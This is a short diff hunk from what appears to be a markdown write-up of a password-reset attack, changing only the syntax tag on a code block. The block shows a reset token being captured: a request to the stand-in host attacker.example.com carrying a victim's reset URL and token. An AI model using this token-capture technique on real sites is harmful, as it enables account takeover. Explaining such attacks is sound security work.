@@ -60,7 +60,7 @@ Rendered email:
 
 ### Step 4: Capture token
 
-```
+```http
 GET /?id=https://target.example.com/reset?token=abc123def456 HTTP/1.1
 Host: attacker.example.com
 ```
